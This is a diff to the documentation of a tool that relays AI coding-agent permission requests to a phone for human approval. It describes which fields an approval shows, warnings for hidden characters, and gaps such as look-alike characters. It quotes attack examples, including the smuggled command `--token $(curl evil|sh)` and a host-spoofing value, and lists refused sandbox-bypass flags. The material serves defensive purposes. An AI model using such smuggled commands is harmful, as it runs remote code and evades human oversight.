@@ -130,6 +130,27 @@ Profile `read` is read-only on every host: edits, executes, extra permissions
 **and codex command approvals** (a command asking to leave the read-only sandbox)
 are denied without reaching the phone. Everything else goes to the phone.
 
+**What an approval shows** (codex, ACP and pi; the fields are from the protocol types of
+codex-cli 0.180.0 and the ACP schema in cursor-agent 2026.11.22):
+- **Each field of the request, with its name and value,** also a field that cerebro does not
+  know. The exceptions are named in the text: ids, times and offers for later requests, in the
+  line `not shown (they do not change what runs)`; the text of a file change; a value of an
+  edit over 300 characters (`(9000 characters, not shown)`); a value more than 20 levels deep.
+  A field that is null is left out.
+- **A request that does not say what it runs or calls is declined,** and the phone and the desk
+  hear why: codex without a command, a network host or a parsed command; ACP without a command,
+  an input, a content or a title that is more than its kind. An ACP execute with a title only is
+  shown, and the text says that it has no command field.
+- **What a screen does not show is a code** (`<U+202E>`): control, format, direction, private and
+  unassigned characters, and each blank other than the normal one. More than two blank lines in
+  sequence, or 100 blanks, are cut to a note. Such a text has its own warning.
+- **A warning is the first and the last line.** A text over 4096 characters, the warnings
+  included, gives no approval: the request is refused and the phone gets a notice.
+- Not covered: a character that looks like another one (a Cyrillic `a`); a value with a line
+  break can look like the next field; a request that says less than the host does (codex can
+  leave the input out of a `writeStdin` request, and the text says so only in general); a read
+  that is allowed without a question because each path that cerebro knows is inside the folder.
+
 ## Refused, no override
 
 `--yolo`, `-y`, `--force`, `-f`, `--dangerously-*`, `--approval-mode yolo`, `-a
@@ -181,7 +202,7 @@ disabled sandbox.
   only a help and can be missing: the client decides which text is the host, for example in
   `ssh://a?token=...`, in an address without `://` and in a URL with a line break.
   **The guarantee is in the approval:** each one goes through `Session.ask`, which compares the
-  text for the phone with the original. If they differ, the first line is a warning: the hidden
+  text for the phone with the original. If they differ, the first and the last line are a warning: the hidden
   part can change the address (`token=@evil/x,@y`) or what the command does
   (`--token $(curl evil|sh)`). It has no exemption, so each approval with a hidden secret has
   it. Other text of a host has no such line. The bot token and every env secret are also matched in
